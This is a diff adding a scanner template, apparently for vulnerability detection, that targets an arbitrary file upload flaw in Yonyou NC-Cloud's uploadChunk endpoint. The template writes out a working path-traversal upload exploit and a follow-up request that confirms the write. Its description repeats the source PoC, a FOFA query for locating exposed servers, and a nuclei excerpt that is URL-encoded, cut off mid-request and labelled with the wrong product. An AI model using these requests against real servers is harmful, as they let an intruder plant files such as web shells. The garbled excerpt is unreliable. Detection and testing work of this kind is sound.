@@ -1,0 +1,139 @@
+Id:
+VulnIde: 'vuln-Tss-5265'
+Name: '用友NC-Cloud uploadChunk 任意文件上传漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/ncchr/pm/fb/attachment/uploadChunk?fileGuid=/../../../nccloud/&chunk=1&chunks=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+      Content-Type: multipart/form-data; boundary=024ff46f71634a1c9bf8ec5820c26fa9
+    AdditionalParams: |-
+      $file_content = randNum(8)
+    PostData: |-
+      --024ff46f71634a1c9bf8ec5820c26fa9
+      Content-Disposition: form-data; name="file"; filename="test.txt"
+
+      $file_content
+      --024ff46f71634a1c9bf8ec5820c26fa9--
+    Remark: '第一步：uploadChunk 路径穿越上传 test.txt，正文为纯数字标记 $file_content'
+  - Method: GET
+    Url: '/nccloud/test.txt'
+    Remark: '第二步：访问上传落点，返回正文等于 $file_content 即判定'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: $file_content
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】用友NC-Cloud uploadChunk 任意文件上传漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E用友NC-Cloud uploadChunk 任意文件上传漏洞%3C/h2%3E
+  %3Ch2%3Efofa%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eapp="用友-NC-Cloud"
+  %3C/pre%3E
+  %3Ch2%3EPOC%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /ncchr/pm/fb/attachment/uploadChunk?fileGuid=/../../../nccloud/&chunk=1&chunks=1 HTTP/1.1
+  Host: {{Hostname}}
+  Content-Type: multipart/form-data; boundary=024ff46f71634a1c9bf8ec5820c26fa9
+  --024ff46f71634a1c9bf8ec5820c26fa9--
+  Content-Disposition: form-data; name="file"; filename="test.txt"
+  1123213
+  --024ff46f71634a1c9bf8ec5820c26fa9--
+  %3C/pre%3E
+  %3Cp%3E文件上传路径访问%3Cbr%3E
+  /nccloud/test.txt%3C/p%3E
+  %3Ch2%3Enuclei批量yaml文件%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eid: yonyou_NCCloud_uploadChunk_upload
+  info:
+   name: 用友NC Cloud uploadChunk任意文件上传漏洞
+   author: afan
+   severity: critical
+   tags: yonyou,changjietong,bjxsec,yonyouoa
+   description: fofa app="畅捷通-TPlus"
+  variables:
+   file_name: "{{to_lower(rand_text_alpha(8))}}.txt"
+   file_content: "{{to_lower(rand_text_alpha(26))}}"
+  requests:
+   - raw:
+   - |
+   POST /ncchr/pm/fb/attachment/uploadChunk?fileGuid=/../../../nccloud/&chunk=1&chunks=1 HTTP/1.1
+   Host: {{Hostname}}
+   Content-Type: multipart/form-data; boundary=024ff46f71634a1c9bf8ec5820c26fa
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-8494）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108494
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友NC-Cloud uploadChunk 任意文件上传漏洞
+    Description: |
+      【语料描述】用友NC-Cloud uploadChunk 任意文件上传漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E用友NC-Cloud uploadChunk 任意文件上传漏洞%3C/h2%3E
+      %3Ch2%3Efofa%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eapp="用友-NC-Cloud"
+      %3C/pre%3E
+      %3Ch2%3EPOC%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /ncchr/pm/fb/attachment/uploadChunk?fileGuid=/../../../nccloud/&chunk=1&chunks=1 HTTP/1.1
+      Host: {{Hostname}}
+      Content-Type: multipart/form-data; boundary=024ff46f71634a1c9bf8ec5820c26fa9
+      --024ff46f71634a1c9bf8ec5820c26fa9--
+      Content-Disposition: form-data; name="file"; filename="test.txt"
+      1123213
+      --024ff46f71634a1c9bf8ec5820c26fa9--
+      %3C/pre%3E
+      %3Cp%3E文件上传路径访问%3Cbr%3E
+      /nccloud/test.txt%3C/p%3E
+      %3Ch2%3Enuclei批量yaml文件%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eid: yonyou_NCCloud_uploadChunk_upload
+      info:
+       name: 用友NC Cloud uploadChunk任意文件上传漏洞
+       author: afan
+       severity: critical
+       tags: yonyou,changjietong,bjxsec,yonyouoa
+       description: fofa app="畅捷通-TPlus"
+      variables:
+       file_name: "{{to_lower(rand_text_alpha(8))}}.txt"
+       file_content: "{{to_lower(rand_text_alpha(26))}}"
+      requests:
+       - raw:
+       - |
+       POST /ncchr/pm/fb/attachment/uploadChunk?fileGuid=/../../../nccloud/&chunk=1&chunks=1 HTTP/1.1
+       Host: {{Hostname}}
+       Content-Type: multipart/form-data; boundary=024ff46f71634a1c9bf8ec5820c26fa
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-8494）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-8494)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-8494). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
